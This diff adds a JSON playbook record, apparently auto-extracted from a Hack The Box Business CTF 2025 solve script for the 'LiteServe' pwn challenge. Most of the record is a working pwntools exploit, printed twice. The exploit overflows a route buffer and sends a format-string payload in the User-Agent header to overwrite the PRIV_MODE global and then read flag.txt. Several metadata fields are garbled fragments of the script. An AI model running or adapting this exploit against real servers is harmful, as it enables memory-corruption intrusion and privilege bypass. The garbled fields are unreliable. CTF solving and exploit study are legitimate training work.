@@ -1,0 +1,164 @@
+{
+  "id": "hackthebox-business-ctf-2025-22de5cab2d1a",
+  "technique_id": "TECH-CC8FBE80E7486B0B",
+  "name": "htb",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "mitigations",
+  "platform": "Business CTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "!/usr/bin/env python3 overflow ctx->debug",
+  "concept": "!/usr/bin/env python3 overflow ctx->debug",
+  "objective": "Use the documented htb script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "htb",
+    "binary_exploitation",
+    "Python"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "hackthebox/business-ctf-2025",
+    "url": "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/LiteServe/htb/solve.py",
+    "author": "hackthebox",
+    "license": "not stated",
+    "path": "pwn/LiteServe/htb/solve.py",
+    "commit": "2fe100549cd0f344d2fd4bb055fb4df0679aecec",
+    "retrieved_at": "2026-11-27T10:06:26.416834+00:00",
+    "content_sha256": "dc9676f0c37ec14b5d0365cf9184db213243263e236aee05179adc79327a1f90",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "51ceb95c109f7ae10112e7c17a0c8992797196c9c0ef6282fb6291ce3cd8590f",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/LiteServe/htb/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/LiteServe/htb/solve.py"
+  ],
+  "source_repository": "hackthebox/business-ctf-2025",
+  "author": "hackthebox",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:06:26.416853+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "htb",
+      "binary_exploitation",
+      "Python"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python3 overflow ctx->debug",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "htb",
+      "phase": "exploitation",
+      "title": "htb",
+      "action": "Run the documented htb script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport socket\nfrom pwn import *\ncontext.terminal = [\"tmux\", \"splitw\", \"-h\"]\n\n_bin = \"../challenge/server\"\nelf = ELF(_bin, checksec=False)\ncontext.binary = elf\n\nip = \"localhost\"\nport = 1337\n\nsock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\nsock.connect((ip, port))\n\ndef send_req_pload(route, headers={}):\n  request = b\"GET \" + route + b\" HTTP/1.1\\r\\n\"\n  for key, value in headers.items():\n    if isinstance(key, str): key = key.encode()\n    if isinstance(value, str): value = value.encode()\n    request += key + b\": \" + value + b\"\\r\\n\"\n  request += b\"\\r\\n\"\n  sock.sendall(request)\n\n# overflow ctx->debug\nroute = b\"pepe.html\"\nroute += b\"A\" * (33 - 4) # \"html\" len = 4\n\ntarget = elf.sym.PRIV_MODE\nvalue = b\"ON\\x00\\x00\"\n\n# fmt str to overwrite global var PRIV_MODE to ON\nwrites = {target : value}\n\nheader_pload = b\"curl\" # \"/\" missaligns the payload - skip it since its not being checked\n\n# use this to find the offset ( = 8 )\n#header_pload += b\"AAAAAAAA%8$p\"\n\n# for some reason, only \"short\" works correctly (or \"int\")\nheader_pload += fmtstr_payload(8, writes, write_size=\"short\", numbwritten=len(header_pload))\n\nheaders = {\"Connection\": \"close\", \"User-Agent\": header_pload}\n\n# overwrite ctx->debug & fmt string payload\nsend_req_pload(route, headers=headers)\n\n# Close the socket\nsock.close()\n\n# get flag now that TESTING_MODE is ON and .txt extension is allowed\nimport requests\nr = requests.get(f\"http://{ip}:{port}/flag.txt\")\nprint(f\"flag = {r.text}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python3 overflow ctx->debug",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "htb",
+      "phase": "exploitation",
+      "title": "htb",
+      "action": "Run the documented htb script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport socket\nfrom pwn import *\ncontext.terminal = [\"tmux\", \"splitw\", \"-h\"]\n\n_bin = \"../challenge/server\"\nelf = ELF(_bin, checksec=False)\ncontext.binary = elf\n\nip = \"localhost\"\nport = 1337\n\nsock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\nsock.connect((ip, port))\n\ndef send_req_pload(route, headers={}):\n  request = b\"GET \" + route + b\" HTTP/1.1\\r\\n\"\n  for key, value in headers.items():\n    if isinstance(key, str): key = key.encode()\n    if isinstance(value, str): value = value.encode()\n    request += key + b\": \" + value + b\"\\r\\n\"\n  request += b\"\\r\\n\"\n  sock.sendall(request)\n\n# overflow ctx->debug\nroute = b\"pepe.html\"\nroute += b\"A\" * (33 - 4) # \"html\" len = 4\n\ntarget = elf.sym.PRIV_MODE\nvalue = b\"ON\\x00\\x00\"\n\n# fmt str to overwrite global var PRIV_MODE to ON\nwrites = {target : value}\n\nheader_pload = b\"curl\" # \"/\" missaligns the payload - skip it since its not being checked\n\n# use this to find the offset ( = 8 )\n#header_pload += b\"AAAAAAAA%8$p\"\n\n# for some reason, only \"short\" works correctly (or \"int\")\nheader_pload += fmtstr_payload(8, writes, write_size=\"short\", numbwritten=len(header_pload))\n\nheaders = {\"Connection\": \"close\", \"User-Agent\": header_pload}\n\n# overwrite ctx->debug & fmt string payload\nsend_req_pload(route, headers=headers)\n\n# Close the socket\nsock.close()\n\n# get flag now that TESTING_MODE is ON and .txt extension is allowed\nimport requests\nr = requests.get(f\"http://{ip}:{port}/flag.txt\")\nprint(f\"flag = {r.text}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python",
+    "pwntools",
+    "checksec"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:06:27.317864+00:00",
+  "updated_at": "2026-11-27T10:06:27.317877+00:00"
+}
